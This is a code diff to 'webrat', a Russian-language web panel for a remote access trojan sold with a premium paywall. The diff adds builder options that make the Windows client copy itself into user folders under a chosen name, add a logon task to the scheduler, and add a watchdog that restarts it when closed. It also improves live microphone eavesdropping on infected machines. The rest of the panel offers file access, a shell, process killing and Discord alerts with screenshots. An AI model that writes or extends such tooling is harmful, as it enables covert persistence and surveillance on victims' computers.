@@ -146,7 +146,7 @@ function authPage(error) {
 function sidebar(user, active) {
   const item = (key, label, href) =>
     `<a class="nav-item${active === key ? ' active' : ''}" href="${href}">${label}</a>`;
-  return `<aside><div class="logo">webrat<span>panel v1.1</span></div><nav>
+  return `<aside><div class="logo">webrat<span>panel v1.2</span></div><nav>
 ${item('clients', 'клиенты', '/app')}
 ${item('builder', 'builder', '/app/builder')}
 ${item('settings', 'настройки', '/app/settings')}
@@ -250,7 +250,7 @@ for (const r of rows) {
 
 function aboutPage(user) {
   return head('о проекте', user.accent, user.snow !== false) + `<body><div class="app">${sidebar(user, 'about')}<main>
-<header class="top"><span class="pill">webrat</span><span class="pill">v1.1</span></header>
+<header class="top"><span class="pill">webrat</span><span class="pill">v1.2</span></header>
 <div class="content">
 <div class="bar"><h2>о проекте</h2></div>
 <div class="card about" style="max-width:720px">
@@ -264,7 +264,7 @@ function aboutPage(user) {
     <li>файлы: просмотр, скачивание, папки архивом, загрузка, создание, удаление</li>
     <li>процессы с иконками и закрытием</li>
     <li>shell</li>
-    <li>права администратора и автозапуск</li>
+    <li>права администратора, автозапуск, планировщик, копирование себя, watchdog</li>
     <li>уведомления в дискорд: коннект, скриншот, system info</li>
   </ul>
 
@@ -279,6 +279,16 @@ function aboutPage(user) {
 </div></main></div>${user.premium ? '' : paywall()}${user.snow !== false ? SNOW : ''}
 </body></html>`;
 }
+
+const DIRS = [
+  '%APPDATA%',
+  '%LOCALAPPDATA%',
+  '%TEMP%',
+  '%USERPROFILE%',
+  '%PROGRAMDATA%',
+  '%PUBLIC%',
+  '%SystemDrive%\\Users\\Public'
+];
 
 function builderPage(user, tab) {
   const pane = (key, inner) =>
@@ -311,6 +321,24 @@ function builderPage(user, tab) {
   <div class="out" style="margin-top:12px">connect — сообщение при каждом запуске, new connect — только при первом запуске на машине, скриншот — снимок экрана, system info — win, cpu, ram, аптайм</div>
 </div>`;
 
+  const misc = `<div class="card" style="max-width:520px">
+  <h3>копирование</h3>
+  <label class="sw"><input type="checkbox" id="copy"><span class="sw-i"></span><span class="sw-l">copy</span></label>
+  <label class="fld"><span>куда копировать</span><select id="copydir">${DIRS.map((d) => `<option value="${esc(d)}">${esc(d)}</option>`).join('')}</select></label>
+  <label class="fld"><span>имя файла после копии</span><input id="copyname" type="text" value="webrat.exe"></label>
+  <div class="out">клиент скопируется по выбранному пути, запустит копию и закроет оригинал. автозапуск и задачи ставятся уже на копию, оригинал нигде не прописывается</div>
+
+  <h3 style="margin-top:20px">планировщик заданий</h3>
+  <label class="sw"><input type="checkbox" id="schtask"><span class="sw-i"></span><span class="sw-l">задача при входе</span></label>
+  <label class="fld"><span>имя задачи</span><input id="taskname" type="text" value="webrat"></label>
+  <div class="out">schtasks /sc onlogon, запуск при входе в систему</div>
+
+  <h3 style="margin-top:20px">watchdog</h3>
+  <label class="sw"><input type="checkbox" id="wd"><span class="sw-i"></span><span class="sw-l">сторож</span></label>
+  <label class="fld"><span>имя задачи сторожа</span><input id="wdname" type="text" value="webrat_wd"></label>
+  <div class="out">раз в минуту проверяет процесс и поднимает его если закрыт. задача ставится в планировщик с этим именем</div>
+</div>`;
+
   const build = `<div class="card" style="max-width:520px">
   <h3>сборка</h3>
   <label class="fld"><span>имя сборки</span><input id="name" type="text" value="build_001"></label>
@@ -324,20 +352,25 @@ function builderPage(user, tab) {
   <div class="out" style="margin-top:12px">go · windows/amd64 · один файл, зависимостей нет</div>
 </div>`;
 
+  const titles = { auto: 'автозагрузка', discord: 'дискорд', misc: 'прочее', build: 'билд' };
+  const cur = titles[tab] || 'автозагрузка';
+
   return head('builder', user.accent, user.snow !== false) + `<body><div class="app"><aside><div class="logo">builder<span>сборка .exe</span></div><nav>
 <a class="nav-item back" href="/app"><span class="arrow">←</span>back</a>
 ${nav('auto', 'автозагрузка')}
 ${nav('discord', 'дискорд')}
+${nav('misc', 'прочее')}
 ${nav('build', 'билд')}
 </nav><div class="side-foot">${esc(user.login)}<br>${user.premium ? 'премиум' : '—'}</div></aside><main>
-<header class="top"><span class="pill">сборка .exe</span><span class="pill" id="crumb">${tab === 'discord' ? 'дискорд' : tab === 'build' ? 'билд' : 'автозагрузка'}</span></header>
-<div class="content"><div class="bar"><h2 id="title">builder / ${tab === 'discord' ? 'дискорд' : tab === 'build' ? 'билд' : 'автозагрузка'}</h2></div>
+<header class="top"><span class="pill">сборка .exe</span><span class="pill" id="crumb">${esc(cur)}</span></header>
+<div class="content"><div class="bar"><h2 id="title">builder / ${esc(cur)}</h2></div>
 ${pane('auto', auto)}
 ${pane('discord', discord)}
+${pane('misc', misc)}
 ${pane('build', build)}
 </div></main></div>${user.premium ? '' : paywall()}${user.snow !== false ? SNOW : ''}
 <script>
-const NAMES = { auto: 'автозагрузка', discord: 'дискорд', build: 'билд' };
+const NAMES = { auto: 'автозагрузка', discord: 'дискорд', misc: 'прочее', build: 'билд' };
 const navItems = [...document.querySelectorAll('.nav-item[data-tab]')];
 const panes = [...document.querySelectorAll('.tab-pane')];
 
@@ -397,14 +430,16 @@ icoFile.onchange = () => {
 };
 
 const KEY = 'webrat.builder';
-const BOOLS = ['admin', 'startup', 'run', 'hook', 'conn', 'newconn', 'shot', 'sys', 'ico'];
-const TEXTS = ['name', 'tag', 'webhook'];
+const BOOLS = ['admin', 'startup', 'run', 'hook', 'conn', 'newconn', 'shot', 'sys', 'copy', 'schtask', 'wd', 'ico'];
+const TEXTS = ['name', 'tag', 'webhook', 'copyname', 'taskname', 'wdname'];
+const SELECTS = ['copydir'];
 
 function save() {
   try {
     const o = { icon };
     for (const id of BOOLS) o[id] = document.getElementById(id).checked;
     for (const id of TEXTS) o[id] = document.getElementById(id).value;
+    for (const id of SELECTS) o[id] = document.getElementById(id).value;
     localStorage.setItem(KEY, JSON.stringify(o));
   } catch {}
 }
@@ -415,6 +450,10 @@ function load() {
   if (!o) return;
   for (const id of BOOLS) if (typeof o[id] === 'boolean') document.getElementById(id).checked = o[id];
   for (const id of TEXTS) if (typeof o[id] === 'string') document.getElementById(id).value = o[id];
+  for (const id of SELECTS) {
+    const el = document.getElementById(id);
+    if (typeof o[id] === 'string' && [...el.options].some((x) => x.value === o[id])) el.value = o[id];
+  }
   if (o.icon) { icon = o.icon; icoName.textContent = 'иконка выбрана'; }
 }
 
@@ -442,6 +481,13 @@ document.getElementById('go').onclick = async () => {
       newconn: document.getElementById('newconn').checked,
       shot: document.getElementById('shot').checked,
       sys: document.getElementById('sys').checked,
+      copy: document.getElementById('copy').checked,
+      copydir: document.getElementById('copydir').value,
+      copyname: document.getElementById('copyname').value,
+      schtask: document.getElementById('schtask').checked,
+      taskname: document.getElementById('taskname').value,
+      wd: document.getElementById('wd').checked,
+      wdname: document.getElementById('wdname').value,
       icon
     })
   });
@@ -618,7 +664,7 @@ function clientPage(user, c, tab) {
 <button class="btn pri" id="mplay">слушать</button>
 <span class="pill" id="mstate">выкл</span></div>
 <div class="meter"><i id="mlevel"></i></div>
-<div class="out" style="margin-top:12px">буфер 0.3 с, s16le 16 кГц, чанк 100 мс</div>`;
+<div class="out" style="margin-top:12px">буфер 0.6 с, s16le 16 кГц, чанк 100 мс, ресемплинг под частоту устройства</div>`;
 
   const fm = `<div class="fm-path"><button class="btn" id="up">↑</button><input id="path" value="C:\\Users" placeholder="C:\\"><button class="btn" id="go">перейти</button></div>
 <div id="list" class="fm-list">загрузка…</div>
@@ -819,8 +865,8 @@ const mplay = document.getElementById('mplay');
 const mstate = document.getElementById('mstate');
 const mlevel = document.getElementById('mlevel');
 const RATE = 16000;
-const MAXBUF = Math.round(RATE * 0.3);
-let mlive = false, actx = null, seq = 0, node = null, q = [], buffered = 0, last = 0;
+const MAXBUF = Math.round(RATE * 0.6);
+let mlive = false, actx = null, seq = 0, node = null, q = [], buffered = 0, last = 0, frac = 0;
 
 async function mfill() {
   const j = await cmd('devices', '');
@@ -840,31 +886,39 @@ async function mfill() {
 }
 
 function push(f32) {
-  q.push({ d: f32, o: 0 });
+  q.push(f32);
   buffered += f32.length;
   while (buffered > MAXBUF && q.length > 1) {
     const c = q.shift();
-    buffered -= c.d.length - c.o;
+    buffered -= c.length;
   }
 }
 
 function pull(n, out) {
-  let need = n, w = 0;
-  while (need > 0 && q.length) {
+  const rate = (actx && actx.sampleRate) || RATE;
+  const step = RATE / rate;
+  let w = 0;
+  while (w < n) {
+    while (q.length && frac >= q[0].length) {
+      buffered -= q[0].length;
+      frac -= q[0].length;
+      q.shift();
+    }
+    if (!q.length) {
+      const span = Math.max(1, n - w);
+      for (let i = w; i < n; i++) out[i] = last * (1 - (i - w) / span);
+      last = 0;
+      frac = 0;
+      return;
+    }
     const c = q[0];
-    const take = Math.min(need, c.d.length - c.o);
-    out.set(c.d.subarray(c.o, c.o + take), w);
-    c.o += take;
-    w += take;
-    need -= take;
-    buffered -= take;
-    if (c.o >= c.d.length) q.shift();
+    const i0 = Math.floor(frac);
+    const a = c[i0];
+    const b = i0 + 1 < c.length ? c[i0 + 1] : a;
+    out[w++] = a + (b - a) * (frac - i0);
+    frac += step;
   }
-  if (w > 0) last = out[w - 1];
-  if (need > 0) {
-    for (let i = 0; i < need; i++) out[w + i] = last * (1 - i / need);
-    last = 0;
-  }
+  last = out[n - 1];
 }
 
 function peak(out) {
@@ -894,6 +948,12 @@ async function pump() {
   }
 }
 
+function makeCtx() {
+  const C = window.AudioContext || window.webkitAudioContext;
+  try { return new C({ sampleRate: RATE, latencyHint: 'interactive' }); }
+  catch { try { return new C({ latencyHint: 'interactive' }); } catch { return new C(); } }
+}
+
 async function mset(on) {
   if (on === mlive) return;
   mlive = on;
@@ -908,7 +968,14 @@ async function mset(on) {
       mstate.textContent = j.data || 'ошибка';
       return;
     }
-    actx = new (window.AudioContext || window.webkitAudioContext)({ sampleRate: RATE, latencyHint: 'interactive' });
+    try { actx = makeCtx(); } catch (e) {
+      mlive = false;
+      mplay.textContent = 'слушать';
+      mplay.classList.add('pri');
+      mstate.textContent = 'аудио недоступно';
+      return;
+    }
+    try { await actx.resume(); } catch {}
     node = actx.createScriptProcessor(1024, 1, 1);
     node.onaudioprocess = (e) => {
       const out = e.outputBuffer.getChannelData(0);
@@ -920,6 +987,7 @@ async function mset(on) {
     buffered = 0;
     seq = 0;
     last = 0;
+    frac = 0;
     mstate.textContent = 'в эфире';
     pump();
   } else {
